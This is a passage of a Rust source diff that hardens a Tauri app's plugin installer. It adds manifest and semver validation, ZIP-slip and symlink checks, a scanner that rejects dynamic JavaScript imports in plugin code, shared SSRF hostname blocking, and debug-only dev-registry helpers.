@@ -9,6 +9,7 @@
 //! - Safely install, back up (1 previous version), roll back, and uninstall
 //!   plugin archives under `<app_data_dir>/plugins/`.
 
+use crate::http_client::is_blocked_hostname;
 use base64::{engine::general_purpose::STANDARD, Engine};
 use reqwest::header::{HeaderMap, HeaderName, HeaderValue};
 use reqwest::{Method, Url};
@@ -17,10 +18,9 @@ use rusqlite::{params, OptionalExtension};
 use serde::{Deserialize, Serialize};
 use serde_json::Value;
 use sha2::{Digest, Sha256};
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
 use std::fs::{self, File};
 use std::io::{self, Cursor, Read};
-use std::net::{IpAddr, Ipv4Addr, Ipv6Addr};
 use std::path::{Component, Path, PathBuf};
 use std::sync::Mutex;
 use tauri::{ipc, AppHandle, Manager, State};
@@ -32,14 +32,31 @@ const MAX_PLUGIN_FILES: usize = 128;
 const MAX_PLUGIN_ENTRY_BYTES: usize = 2 * 1024 * 1024;
 const MAX_PLUGIN_HTTP_BODY_BYTES: usize = 4 * 1024 * 1024;
 const MAX_PLUGIN_KV_VALUE_BYTES: usize = 256 * 1024;
+const MAX_PLUGIN_KV_KEYS: i64 = 256;
 const MAX_PLUGIN_ASSET_BYTES: usize = 2 * 1024 * 1024;
 const MAX_PLUGIN_DOWNLOAD_BYTES: usize = 256 * 1024 * 1024;
 const MAX_PLUGIN_DOWNLOAD_REDIRECTS: usize = 5;
+const MAX_PLUGIN_URL_MATCH_PATTERNS: usize = 32;
 const MAX_STAGED_ARCHIVES: usize = 3;
+
+/// Serializes plugin filesystem lifecycle transitions (install / rollback / uninstall).
+static LIFECYCLE_LOCK: Mutex<()> = Mutex::new(());
+
+struct StagedArchive {
+    bytes: Vec<u8>,
+    manifest: SourceManifest,
+    order: u64,
+}
+
+#[derive(Default)]
+struct StagingStore {
+    entries: HashMap<String, StagedArchive>,
+    next_order: u64,
+}
 
 #[derive(Default)]
 pub struct PluginStagingState {
-    staged: Mutex<HashMap<String, Vec<u8>>>,
+    staged: Mutex<StagingStore>,
 }
 
 #[derive(Clone, Debug, Serialize)]
@@ -82,16 +99,84 @@ pub struct InstalledPluginInfo {
 pub fn is_valid_plugin_id(id: &str) -> bool {
     let bytes = id.as_bytes();
     (2..=64).contains(&bytes.len())
-        && bytes[0].is_ascii_alphanumeric()
+        && (bytes[0].is_ascii_lowercase() || bytes[0].is_ascii_digit())
+        && !id.contains("..")
+        && !id.ends_with('.')
+        && !id.ends_with('-')
+        && !id.ends_with(".bak")
         && bytes
             .iter()
             .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || matches!(b, b'.' | b'_' | b'-'))
 }
 
+fn parse_semver_core(value: &str) -> Option<(u64, u64, u64)> {
+    let core = value.split('-').next()?;
+    let mut parts = core.split('.');
+    let major = parts.next()?.parse::<u64>().ok()?;
+    let minor = parts.next()?.parse::<u64>().ok()?;
+    let patch = parts.next()?.parse::<u64>().ok()?;
+    if parts.next().is_some() {
+        return None;
+    }
+    Some((major, minor, patch))
+}
+
 fn is_valid_semver(value: &str) -> bool {
-    let core = value.split('-').next().unwrap_or("");
+    let (core, pre) = match value.split_once('-') {
+        Some((c, p)) => (c, Some(p)),
+        None => (value, None),
+    };
     let parts: Vec<&str> = core.split('.').collect();
-    parts.len() == 3 && parts.iter().all(|p| !p.is_empty() && p.bytes().all(|b| b.is_ascii_digit()))
+    if parts.len() != 3
+        || !parts
+            .iter()
+            .all(|p| !p.is_empty() && p.bytes().all(|b| b.is_ascii_digit()))
+    {
+        return false;
+    }
+    match pre {
+        None => true,
+        Some(p) => {
+            !p.is_empty()
+                && p.bytes()
+                    .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-'))
+        }
+    }
+}
+
+pub fn compare_semver(left: &str, right: &str) -> std::cmp::Ordering {
+    let a = parse_semver_core(left).unwrap_or((0, 0, 0));
+    let b = parse_semver_core(right).unwrap_or((0, 0, 0));
+    a.cmp(&b)
+}
+
+pub fn current_plugin_platform() -> &'static str {
+    #[cfg(target_os = "ios")]
+    {
+        "ios"
+    }
+    #[cfg(target_os = "android")]
+    {
+        "android"
+    }
+    #[cfg(not(any(target_os = "ios", target_os = "android")))]
+    {
+        "desktop"
+    }
+}
+
+pub fn check_manifest_compatibility(
+    manifest: &SourceManifest,
+    app_version: &str,
+    platform: &str,
+) -> Result<(), String> {
+    if !manifest.platforms.iter().any(|p| p == platform) {
+        return Err("unsupported_platform".into());
+    }
+    if compare_semver(app_version, &manifest.min_app_version) == std::cmp::Ordering::Less {
+        return Err("app_version_too_old".into());
+    }
+    Ok(())
 }
 
 pub fn is_safe_domain_pattern(pattern: &str) -> bool {
@@ -99,10 +184,20 @@ pub fn is_safe_domain_pattern(pattern: &str) -> bool {
         return false;
     }
     let host = pattern.strip_prefix("*.").unwrap_or(pattern);
-    if !host.contains('.') {
+    let labels: Vec<&str> = host.split('.').collect();
+    if labels.len() < 2 {
         return false;
     }
-    host.split('.').all(|label| {
+    let Some(tld) = labels.last() else {
+        return false;
+    };
+    if tld.len() < 2 || !tld.bytes().all(|b| b.is_ascii_alphabetic()) {
+        return false;
+    }
+    if is_blocked_hostname(host) {
+        return false;
+    }
+    labels.iter().all(|label| {
         !label.is_empty()
             && label.len() <= 63
             && !label.starts_with('-')
@@ -111,6 +206,129 @@ pub fn is_safe_domain_pattern(pattern: &str) -> bool {
                 .bytes()
                 .all(|b| b.is_ascii_alphanumeric() || b == b'-')
     })
+}
+
+pub fn is_valid_url_match_pattern(pattern: &str) -> bool {
+    if pattern.is_empty() || pattern.len() > 256 {
+        return false;
+    }
+    let Some(rest) = pattern.strip_prefix("https://") else {
+        return false;
+    };
+    let Some((host, path)) = rest.split_once('/') else {
+        return false;
+    };
+    if host.is_empty()
+        || !is_safe_domain_pattern(host)
+        || path
+            .bytes()
+            .any(|b| b < 0x20 || b == 0x7f || b.is_ascii_whitespace())
+    {
+        return false;
+    }
+    true
+}
+
+fn validate_manifest_auth(auth: &Value) -> Result<(), String> {
+    let obj = auth
+        .as_object()
+        .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+    let kind = obj
+        .get("type")
+        .and_then(|v| v.as_str())
+        .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+    match kind {
+        "none" => Ok(()),
+        "form" => {
+            let fields = obj
+                .get("fields")
+                .and_then(|v| v.as_array())
+                .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+            if fields.is_empty() || fields.len() > 16 {
+                return Err("invalid_plugin_auth".into());
+            }
+            for field in fields {
+                let fobj = field
+                    .as_object()
+                    .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+                let name = fobj
+                    .get("name")
+                    .and_then(|v| v.as_str())
+                    .map(str::trim)
+                    .unwrap_or("");
+                let label = fobj
+                    .get("label")
+                    .and_then(|v| v.as_str())
+                    .map(str::trim)
+                    .unwrap_or("");
+                let ftype = fobj.get("type").and_then(|v| v.as_str()).unwrap_or("");
+                if name.is_empty()
+                    || name.len() > 64
+                    || label.is_empty()
+                    || label.len() > 128
+                    || !matches!(ftype, "text" | "email" | "password")
+                {
+                    return Err("invalid_plugin_auth".into());
+                }
+            }
+            Ok(())
+        }
+        "webview-cookies" => {
+            let login_raw = obj
+                .get("loginUrl")
+                .and_then(|v| v.as_str())
+                .map(str::trim)
+                .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+            let login_url =
+                Url::parse(login_raw).map_err(|_| "invalid_plugin_auth".to_owned())?;
+            if !is_safe_public_https_url(&login_url) {
+                return Err("invalid_plugin_auth".into());
+            }
+            let Some(login_host) = login_url.host_str() else {
+                return Err("invalid_plugin_auth".into());
+            };
+            if !is_safe_domain_pattern(login_host.trim_end_matches('.')) {
+                return Err("invalid_plugin_auth".into());
+            }
+            let cookie_domains = obj
+                .get("cookieDomains")
+                .and_then(|v| v.as_array())
+                .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+            if cookie_domains.is_empty() || cookie_domains.len() > 32 {
+                return Err("invalid_plugin_auth".into());
+            }
+            for domain in cookie_domains {
+                let Some(raw) = domain.as_str() else {
+                    return Err("invalid_plugin_auth".into());
+                };
+                if !is_safe_domain_pattern(raw.trim().trim_start_matches('.')) {
+                    return Err("invalid_plugin_auth".into());
+                }
+            }
+            let signed_in = obj
+                .get("signedInCookies")
+                .and_then(|v| v.as_array())
+                .ok_or_else(|| "invalid_plugin_auth".to_owned())?;
+            if signed_in.is_empty() || signed_in.len() > 32 {
+                return Err("invalid_plugin_auth".into());
+            }
+            for cookie_name in signed_in {
+                let Some(name) = cookie_name.as_str() else {
+                    return Err("invalid_plugin_auth".into());
+                };
+                if !crate::plugin_secrets::is_valid_cookie_name(name) {
+                    return Err("invalid_plugin_auth".into());
+                }
+            }
+            if let Some(flag) = obj.get("allowBrowserCookieImport") {
+                if !flag.is_boolean() {
+                    return Err("invalid_plugin_auth".into());
+                }
+            }
+            Ok(())
+        }
+        _ => Err("invalid_plugin_auth".into()),
+    }
 }
 
 pub fn is_safe_relative_path(rel: &str) -> bool {
@@ -122,6 +340,100 @@ pub fn is_safe_relative_path(rel: &str) -> bool {
         && path
             .components()
             .all(|c| matches!(c, Component::Normal(_)))
+}
+
+fn skip_to_line_terminator(code: &str, start: usize) -> usize {
+    for (offset, ch) in code[start..].char_indices() {
+        if matches!(ch, '\n' | '\r' | '\u{2028}' | '\u{2029}') {
+            return start + offset + ch.len_utf8();
+        }
+    }
+    code.len()
+}
+
+/// Mirrors `findForbiddenPluginSyntax` in `src/core/plugins/sandboxRunner.ts`:
+/// rejects `import(...)` and `import.meta` (including spread syntax `...import(`,
+/// all ECMAScript line terminators, and Annex B HTML comments `<!--` / `-->`),
+/// while allowing single-dot property access (`obj.import(...)`) and identifiers
+/// (`reimport(...)`, `importer`).
+pub fn has_forbidden_import_syntax(code: &str) -> bool {
+    let bytes = code.as_bytes();
+    let needle = b"import";
+    if bytes.len() < needle.len() + 1 {
+        return false;
+    }
+    let mut i = 0;
+    while i + needle.len() < bytes.len() {
+        if &bytes[i..i + needle.len()] == needle {
+            let boundary_ok = i == 0 || {
+                let prev = bytes[i - 1];
+                let is_single_dot_property = prev == b'.' && (i < 2 || bytes[i - 2] != b'.');
+                !prev.is_ascii_alphanumeric()
+                    && !matches!(prev, b'_' | b'$')
+                    && !is_single_dot_property
+            };
+            if boundary_ok {
+                let mut j = i + needle.len();
+                loop {
+                    // Skip whitespace (ASCII and Unicode) and JS comments.
+                    while j < bytes.len() {
+                        if bytes[j].is_ascii_whitespace() {
+                            j += 1;
+                        } else if let Some(ch) =
+                            code[j..].chars().next().filter(|c| c.is_whitespace() || *c == '\u{feff}')
+                        {
+                            j += ch.len_utf8();
+                        } else {
+                            break;
+                        }
+                    }
+                    if bytes[j..].starts_with(b"/*") {
+                        if let Some(end) = code[j + 2..].find("*/") {
+                            j = j + 2 + end + 2;
+                            continue;
+                        }
+                        j = bytes.len();
+                        break;
+                    }
+                    if bytes[j..].starts_with(b"//") {
+                        j = skip_to_line_terminator(code, j + 2);
+                        continue;
+                    }
+                    if bytes[j..].starts_with(b"<!--") {
+                        j = skip_to_line_terminator(code, j + 4);
+                        continue;
+                    }
+                    if bytes[j..].starts_with(b"-->") {
+                        j = skip_to_line_terminator(code, j + 3);
+                        continue;
+                    }
+                    break;
+                }
+                if j < bytes.len() && matches!(bytes[j], b'(' | b'.') {
+                    return true;
+                }
+            }
+        }
+        i += 1;
+    }
+    false
+}
+
+fn validate_entry_source(source: &str) -> Result<(), String> {
+    if has_forbidden_import_syntax(source) {
+        return Err("plugin_forbidden_syntax".into());
+    }
+    Ok(())
+}
+
+fn read_and_validate_entry_file(entry_path: &Path) -> Result<String, String> {
+    let meta = fs::metadata(entry_path).map_err(|_| "missing_plugin_entry".to_owned())?;
+    if !meta.is_file() || meta.len() as usize > MAX_PLUGIN_ENTRY_BYTES {
+        return Err("invalid_plugin_entry".into());
+    }
+    let source = fs::read_to_string(entry_path).map_err(|_| "invalid_plugin_entry".to_owned())?;
+    validate_entry_source(&source)?;
+    Ok(source)
 }
 
 fn is_valid_capability(value: &str) -> bool {
@@ -167,39 +479,26 @@ pub fn validate_manifest(manifest: SourceManifest) -> Result<SourceManifest, Str
     {
         return Err("invalid_plugin_asset_domains".into());
     }
+    if manifest.url_match_patterns.len() > MAX_PLUGIN_URL_MATCH_PATTERNS
+        || !manifest
+            .url_match_patterns
+            .iter()
+            .all(|p| is_valid_url_match_pattern(p))
+    {
+        return Err("invalid_plugin_url_match_patterns".into());
+    }
+    if let Some(ref auth) = manifest.auth {
+        validate_manifest_auth(auth)?;
+    }
     if !is_safe_relative_path(&manifest.entry) {
         return Err("invalid_plugin_entry".into());
     }
     Ok(manifest)
 }
 
-fn is_blocked_ip(ip: IpAddr) -> bool {
-    match ip {
-        IpAddr::V4(v4) => {
-            v4.is_loopback()
-                || v4.is_private()
-                || v4.is_link_local()
-                || v4.is_broadcast()
-                || v4.is_documentation()
-                || v4.is_unspecified()
-                || v4 == Ipv4Addr::new(100, 64, 0, 0)
-                || (v4.octets()[0] == 100 && (v4.octets()[1] & 0b1100_0000) == 64)
-        }
-        IpAddr::V6(v6) => {
-            v6.is_loopback()
-                || v6.is_unspecified()
-                || v6.is_multicast()
-                || (v6.segments()[0] & 0xfe00) == 0xfc00
-                || (v6.segments()[0] & 0xffc0) == 0xfe80
-                || v6.to_ipv4_mapped().is_some_and(|v4| is_blocked_ip(IpAddr::V4(v4)))
-                || v6 == Ipv6Addr::LOCALHOST
-        }
-    }
-}
-
 fn host_matches_pattern(host: &str, pattern: &str) -> bool {
-    let host = host.to_ascii_lowercase();
-    let pattern = pattern.to_ascii_lowercase();
+    let host = host.trim_end_matches('.').to_ascii_lowercase();
+    let pattern = pattern.trim_end_matches('.').to_ascii_lowercase();
     if let Some(suffix) = pattern.strip_prefix("*.") {
         host.ends_with(&format!(".{suffix}"))
     } else {
@@ -219,15 +518,9 @@ pub fn is_https_url_allowed(raw_url: &str, allowed_domains: &[String]) -> bool {
     let Some(host) = parsed.host_str() else {
         return false;
     };
-    let lower = host.to_ascii_lowercase();
-    if lower == "localhost" || lower.ends_with(".local") {
+    let lower = host.trim_end_matches('.').to_ascii_lowercase();
+    if is_blocked_hostname(&lower) {
         return false;
-    }
-    let stripped = lower.trim_start_matches('[').trim_end_matches(']');
-    if let Ok(ip) = stripped.parse::<IpAddr>() {
-        if is_blocked_ip(ip) {
-            return false;
-        }
     }
     allowed_domains
         .iter()
@@ -282,7 +575,7 @@ fn read_manifest_from_dir(dir: &Path) -> Result<SourceManifest, String> {
     validate_manifest(parsed)
 }
 
-fn list_plugins_in_root(root: &Path) -> Result<Vec<InstalledPluginInfo>, String> {
+pub(crate) fn list_plugins_in_root(root: &Path) -> Result<Vec<InstalledPluginInfo>, String> {
     if !root.exists() {
         return Ok(Vec::new());
     }
@@ -311,15 +604,23 @@ pub fn plugin_list(app: AppHandle) -> Result<Vec<InstalledPluginInfo>, String> {
     list_plugins_in_root(&root)
 }
 
-fn install_zip_into_root(root: &Path, bytes: Vec<u8>) -> Result<SourceManifest, String> {
+fn install_zip_into_root_checked(
+    root: &Path,
+    bytes: Vec<u8>,
+    expected: Option<(&str, &str)>,
+    compat: Option<(&str, &str)>,
+) -> Result<SourceManifest, String> {
     if bytes.is_empty() || bytes.len() > MAX_PLUGIN_ARCHIVE_BYTES {
         return Err("invalid_plugin_archive_size".into());
     }
+    let _lifecycle_guard = LIFECYCLE_LOCK
+        .lock()
+        .map_err(|_| "lifecycle_lock_error".to_owned())?;
     fs::create_dir_all(root).map_err(|e| e.to_string())?;
 
     let mut archive = zip::ZipArchive::new(Cursor::new(bytes))
         .map_err(|_| "invalid_plugin_archive".to_owned())?;
-    if archive.len() == 0 || archive.len() > MAX_PLUGIN_FILES {
+    if archive.is_empty() || archive.len() > MAX_PLUGIN_FILES {
         return Err("invalid_plugin_archive_entries".into());
     }
 
@@ -327,11 +628,20 @@ fn install_zip_into_root(root: &Path, bytes: Vec<u8>) -> Result<SourceManifest, 
     fs::create_dir_all(&staging).map_err(|e| e.to_string())?;
     let result = (|| -> Result<SourceManifest, String> {
         let mut total_unpacked: u64 = 0;
+        let mut seen_lower: HashSet<String> = HashSet::new();
+        let mut exact_names: HashSet<String> = HashSet::new();
         for index in 0..archive.len() {
             let mut file = archive
                 .by_index(index)
                 .map_err(|_| "invalid_plugin_archive".to_owned())?;
-            if file.is_dir() || file.is_symlink() {
+            if file.is_symlink()
+                || file
+                    .unix_mode()
+                    .is_some_and(|m| (m & 0o170000) == 0o120000)
+            {
+                return Err("invalid_plugin_archive".into());
+            }
+            if file.is_dir() {
                 continue;
             }
             let name = file
@@ -341,22 +651,41 @@ fn install_zip_into_root(root: &Path, bytes: Vec<u8>) -> Result<SourceManifest, 
             if !is_safe_relative_path(&name) {
                 return Err("invalid_plugin_path".into());
             }
+            if !seen_lower.insert(name.to_ascii_lowercase()) {
+                return Err("duplicate_plugin_path".into());
+            }
             let target = staging.join(&name);
             if let Some(parent) = target.parent() {
                 fs::create_dir_all(parent).map_err(|e| e.to_string())?;
             }
             let mut out = File::create(&target).map_err(|e| e.to_string())?;
-            let mut limited = (&mut file).take(MAX_PLUGIN_UNPACKED_BYTES - total_unpacked + 1);
+            let remaining = MAX_PLUGIN_UNPACKED_BYTES
+                .saturating_sub(total_unpacked)
+                .saturating_add(1);
+            let mut limited = (&mut file).take(remaining);
             let written = io::copy(&mut limited, &mut out).map_err(|e| e.to_string())?;
             total_unpacked = total_unpacked.saturating_add(written);
             if total_unpacked > MAX_PLUGIN_UNPACKED_BYTES {
                 return Err("plugin_archive_too_large".into());
             }
+            exact_names.insert(name);
+        }
+        if !exact_names.contains("manifest.json") {
+            return Err("missing_plugin_manifest".into());
         }
         let manifest = read_manifest_from_dir(&staging)?;
-        if !staging.join(&manifest.entry).is_file() {
+        if let Some((expected_id, expected_version)) = expected {
+            if manifest.id != expected_id || manifest.version != expected_version {
+                return Err("staged_plugin_mismatch".into());
+            }
+        }
+        if let Some((app_version, platform)) = compat {
+            check_manifest_compatibility(&manifest, app_version, platform)?;
+        }
+        if !exact_names.contains(&manifest.entry) {
             return Err("missing_plugin_entry".into());
         }
+        read_and_validate_entry_file(&staging.join(&manifest.entry))?;
         let dest = root.join(&manifest.id);
         let backup = root.join(format!("{}.bak", manifest.id));
         if backup.exists() {
@@ -379,6 +708,11 @@ fn install_zip_into_root(root: &Path, bytes: Vec<u8>) -> Result<SourceManifest, 
     result
 }
 
+#[cfg(test)]
+fn install_zip_into_root(root: &Path, bytes: Vec<u8>) -> Result<SourceManifest, String> {
+    install_zip_into_root_checked(root, bytes, None, None)
+}
+
 fn sha256_hex(bytes: &[u8]) -> String {
     let digest = Sha256::digest(bytes);
     let mut hex = String::with_capacity(64);
@@ -395,17 +729,25 @@ fn inspect_zip_manifest(bytes: &[u8]) -> Result<(SourceManifest, String), String
     }
     let mut archive = zip::ZipArchive::new(Cursor::new(bytes))
         .map_err(|_| "invalid_plugin_archive".to_owned())?;
-    if archive.len() == 0 || archive.len() > MAX_PLUGIN_FILES {
+    if archive.is_empty() || archive.len() > MAX_PLUGIN_FILES {
         return Err("invalid_plugin_archive_entries".into());
     }
     let mut total_unpacked: u64 = 0;
     let mut manifest_raw: Option<String> = None;
-    let mut file_names = Vec::new();
+    let mut seen_lower: HashSet<String> = HashSet::new();
+    let mut file_sizes: HashMap<String, u64> = HashMap::new();
     for index in 0..archive.len() {
         let mut file = archive
             .by_index(index)
             .map_err(|_| "invalid_plugin_archive".to_owned())?;
-        if file.is_dir() || file.is_symlink() {
+        if file.is_symlink()
+            || file
+                .unix_mode()
+                .is_some_and(|m| (m & 0o170000) == 0o120000)
+        {
+            return Err("invalid_plugin_archive".into());
+        }
+        if file.is_dir() {
             continue;
         }
         let name = file
@@ -415,26 +757,61 @@ fn inspect_zip_manifest(bytes: &[u8]) -> Result<(SourceManifest, String), String
         if !is_safe_relative_path(&name) {
             return Err("invalid_plugin_path".into());
         }
-        total_unpacked = total_unpacked.saturating_add(file.size());
+        if !seen_lower.insert(name.to_ascii_lowercase()) {
+            return Err("duplicate_plugin_path".into());
+        }
+        let remaining = MAX_PLUGIN_UNPACKED_BYTES
+            .saturating_sub(total_unpacked)
+            .saturating_add(1);
+        let mut limited = (&mut file).take(remaining);
+        let actual_size = if name == "manifest.json" {
+            let mut buf = Vec::new();
+            limited
+                .read_to_end(&mut buf)
+                .map_err(|_| "invalid_plugin_archive".to_owned())?;
+            if buf.len() > 256 * 1024 {
+                return Err("invalid_plugin_manifest".into());
+            }
+            let len = buf.len() as u64;
+            manifest_raw = Some(
+                String::from_utf8(buf).map_err(|_| "invalid_plugin_manifest".to_owned())?,
+            );
+            len
+        } else {
+            io::copy(&mut limited, &mut io::sink())
+                .map_err(|_| "invalid_plugin_archive".to_owned())?
+        };
+        total_unpacked = total_unpacked.saturating_add(actual_size);
         if total_unpacked > MAX_PLUGIN_UNPACKED_BYTES {
             return Err("plugin_archive_too_large".into());
         }
-        if name == "manifest.json" {
-            let mut raw = String::new();
-            let mut limited = (&mut file).take(256 * 1024);
-            limited
-                .read_to_string(&mut raw)
-                .map_err(|_| "invalid_plugin_manifest".to_owned())?;
-            manifest_raw = Some(raw);
-        }
-        file_names.push(name);
+        file_sizes.insert(name, actual_size);
     }
     let raw = manifest_raw.ok_or_else(|| "missing_plugin_manifest".to_owned())?;
     let parsed: SourceManifest =
         serde_json::from_str(&raw).map_err(|_| "invalid_plugin_manifest".to_owned())?;
     let manifest = validate_manifest(parsed)?;
-    if !file_names.iter().any(|name| name == &manifest.entry) {
+    let Some(&entry_size) = file_sizes.get(&manifest.entry) else {
         return Err("missing_plugin_entry".into());
+    };
+    if entry_size as usize > MAX_PLUGIN_ENTRY_BYTES {
+        return Err("invalid_plugin_entry".into());
+    }
+    {
+        let mut entry_file = archive
+            .by_name(&manifest.entry)
+            .map_err(|_| "missing_plugin_entry".to_owned())?;
+        let mut entry_buf = Vec::with_capacity(entry_size as usize);
+        (&mut entry_file)
+            .take((MAX_PLUGIN_ENTRY_BYTES as u64).saturating_add(1))
+            .read_to_end(&mut entry_buf)
+            .map_err(|_| "invalid_plugin_entry".to_owned())?;
+        if entry_buf.len() > MAX_PLUGIN_ENTRY_BYTES {
+            return Err("invalid_plugin_entry".into());
+        }
+        let entry_source =
+            String::from_utf8(entry_buf).map_err(|_| "invalid_plugin_entry".to_owned())?;
+        validate_entry_source(&entry_source)?;
     }
     Ok((manifest, sha256_hex(bytes)))
 }
@@ -446,25 +823,18 @@ pub(crate) fn is_safe_public_https_url(target: &Url) -> bool {
     let Some(host) = target.host_str() else {
         return false;
     };
-    let lower = host.to_ascii_lowercase();
-    if lower == "localhost" || lower.ends_with(".local") {
-        return false;
-    }
-    let stripped = lower.trim_start_matches('[').trim_end_matches(']');
-    if let Ok(ip) = stripped.parse::<IpAddr>() {
-        if is_blocked_ip(ip) {
-            return false;
-        }
-    }
-    true
+    !is_blocked_hostname(host)
 }
 
 fn stage_bytes(
     state: &PluginStagingState,
     bytes: Vec<u8>,
     expected_sha256: Option<&str>,
+    app_version: &str,
+    platform: &str,
 ) -> Result<StagedPluginPreview, String> {
     let (manifest, sha256) = inspect_zip_manifest(&bytes)?;
+    check_manifest_compatibility(&manifest, app_version, platform)?;
     if let Some(expected) = expected_sha256.map(str::trim).filter(|s| !s.is_empty()) {
         if !expected.eq_ignore_ascii_case(&sha256) {
             return Err("sha256_mismatch".into());
@@ -473,10 +843,28 @@ fn stage_bytes(
     let size_bytes = bytes.len();
     let stage_id = uuid::Uuid::new_v4().to_string();
     let mut guard = state.staged.lock().map_err(|_| "staging_error".to_owned())?;
-    if guard.len() >= MAX_STAGED_ARCHIVES {
-        guard.clear();
+    while guard.entries.len() >= MAX_STAGED_ARCHIVES {
+        if let Some(oldest_key) = guard
+            .entries
+            .iter()
+            .min_by_key(|(_, entry)| entry.order)
+            .map(|(key, _)| key.clone())
+        {
+            guard.entries.remove(&oldest_key);
+        } else {
+            break;
+        }
     }
-    guard.insert(stage_id.clone(), bytes);
+    let order = guard.next_order;
+    guard.next_order = guard.next_order.saturating_add(1);
+    guard.entries.insert(
+        stage_id.clone(),
+        StagedArchive {
+            bytes,
+            manifest: manifest.clone(),
+            order,
+        },
+    );
     Ok(StagedPluginPreview {
         stage_id,
         manifest,
@@ -489,11 +877,19 @@ fn stage_bytes(
 /// confirmation dialog before writing anything to disk.
 #[tauri::command]
 pub fn plugin_stage_zip(
+    app: AppHandle,
     state: State<'_, PluginStagingState>,
     bytes: Vec<u8>,
     expected_sha256: Option<String>,
 ) -> Result<StagedPluginPreview, String> {
-    stage_bytes(&state, bytes, expected_sha256.as_deref())
+    let app_version = app.package_info().version.to_string();
+    stage_bytes(
+        &state,
+        bytes,
+        expected_sha256.as_deref(),
+        &app_version,
+        current_plugin_platform(),
+    )
 }
 
 async fn fetch_public_https_bytes(
@@ -557,6 +953,7 @@ async fn fetch_public_https_bytes(
 /// optional SHA-256, and stage it for user permission confirmation.
 #[tauri::command]
 pub async fn plugin_stage_url(
+    app: AppHandle,
     state: State<'_, PluginStagingState>,
     url: String,
     expected_sha256: Option<String>,
@@ -568,7 +965,14 @@ pub async fn plugin_stage_url(
         "invalid_plugin_archive_size",
     )
     .await?;
-    stage_bytes(&state, bytes, expected_sha256.as_deref())
+    let app_version = app.package_info().version.to_string();
+    stage_bytes(
+        &state,
+        bytes,
+        expected_sha256.as_deref(),
+        &app_version,
+        current_plugin_platform(),
+    )
 }
 
 /// Fetch a user-subscribed `registry.json` index over public HTTPS (no cookies, 1 MB cap).
@@ -584,20 +988,110 @@ pub async fn plugin_fetch_registry(url: String) -> Result<String, String> {
     String::from_utf8(bytes).map_err(|_| "invalid_registry_utf8".to_owned())
 }
 
+#[cfg(debug_assertions)]
+fn dev_workspace_plugins_dir() -> Option<PathBuf> {
+    let dir = Path::new(env!("CARGO_MANIFEST_DIR"))
+        .parent()?
+        .join("packages")
+        .join("plugins");
+    dir.is_dir().then_some(dir)
+}
+
+/// Debug-only helper allowing `pnpm app:dev` to browse `<workspace>/packages/plugins/registry.json`
+/// without weakening production HTTPS/SSRF rules. Compiled out of all release builds.
+#[cfg(debug_assertions)]
+#[tauri::command]
+pub fn plugin_read_dev_registry() -> Result<Option<String>, String> {
+    let Some(dir) = dev_workspace_plugins_dir() else {
+        return Ok(None);
+    };
+    let path = dir.join("registry.json");
+    if !path.is_file() {
+        return Ok(None);
+    }
+    let bytes = fs::read(&path).map_err(|_| "dev_registry_read_failed".to_owned())?;
+    if bytes.len() > MAX_PLUGIN_REGISTRY_BYTES {
+        return Err("registry_too_large".to_owned());
+    }
+    String::from_utf8(bytes)
+        .map(Some)
+        .map_err(|_| "invalid_registry_utf8".to_owned())
+}
+
+/// Debug-only helper staging a `.plipx` archive directly from `<workspace>/packages/plugins/`
+/// through the full SHA-256, ZIP-slip, manifest, and syntax verification pipeline.
+#[cfg(debug_assertions)]
+#[tauri::command]
+pub fn plugin_stage_dev_package(
+    app: AppHandle,
+    state: State<'_, PluginStagingState>,
+    file_name: String,
+    expected_sha256: Option<String>,
+) -> Result<StagedPluginPreview, String> {
+    let trimmed = file_name.trim();
+    if trimmed.is_empty()
+        || !trimmed.ends_with(".plipx")
+        || trimmed.contains('/')
+        || trimmed.contains('\\')
+        || trimmed.contains("..")
+    {
+        return Err("invalid_plugin_path".to_owned());
+    }
+    let dir = dev_workspace_plugins_dir().ok_or_else(|| "dev_plugins_dir_missing".to_owned())?;
+    let path = dir.join(trimmed);
+    let bytes = fs::read(&path).map_err(|_| "download_failed".to_owned())?;
+    let app_version = app.package_info().version.to_string();
+    stage_bytes(
+        &state,
+        bytes,
+        expected_sha256.as_deref(),
+        &app_version,
+        current_plugin_platform(),
+    )
+}
+
+fn reconcile_vault_for_manifest(
+    secrets_dir: &Path,
+    manifest: &SourceManifest,
+) -> Result<(), String> {
+    if crate::plugin_secrets::manifest_auth_kind(manifest) == "none" {
+        crate::plugin_secrets::clear_plugin_secrets(secrets_dir, &manifest.id)
+    } else {
+        crate::plugin_secrets::prune_vault_origins(secrets_dir, &manifest.id, &manifest.domains)
+    }
+}
+
 #[tauri::command]
 pub fn plugin_commit_staged(
     app: AppHandle,
     state: State<'_, PluginStagingState>,
     stage_id: String,
 ) -> Result<SourceManifest, String> {
-    let bytes = {
+    let staged = {
         let mut guard = state.staged.lock().map_err(|_| "staging_error".to_owned())?;
         guard
+            .entries
             .remove(&stage_id)
             .ok_or_else(|| "staged_plugin_missing".to_owned())?
     };
+    let (inspected, _) = inspect_zip_manifest(&staged.bytes)?;
+    if inspected.id != staged.manifest.id || inspected.version != staged.manifest.version {
+        return Err("staged_plugin_mismatch".into());
+    }
+    let app_version = app.package_info().version.to_string();
+    let platform = current_plugin_platform();
+    check_manifest_compatibility(&inspected, &app_version, platform)?;
+    crate::plugin_secrets::close_plugin_login_window(&app, &staged.manifest.id);
     let root = plugins_root(&app)?;
-    install_zip_into_root(&root, bytes)
+    let manifest = install_zip_into_root_checked(
+        &root,
+        staged.bytes,
+        Some((&staged.manifest.id, &staged.manifest.version)),
+        Some((&app_version, platform)),
+    )?;
+    let secrets_dir = crate::plugin_secrets::secrets_root(&app)?;
+    let _ = reconcile_vault_for_manifest(&secrets_dir, &manifest);
+    Ok(manifest)
 }
 
 #[tauri::command]
@@ -606,37 +1100,118 @@ pub fn plugin_discard_staged(
     stage_id: String,
 ) -> Result<(), String> {
     let mut guard = state.staged.lock().map_err(|_| "staging_error".to_owned())?;
-    guard.remove(&stage_id);
+    guard.entries.remove(&stage_id);
     Ok(())
 }
 
-#[tauri::command]
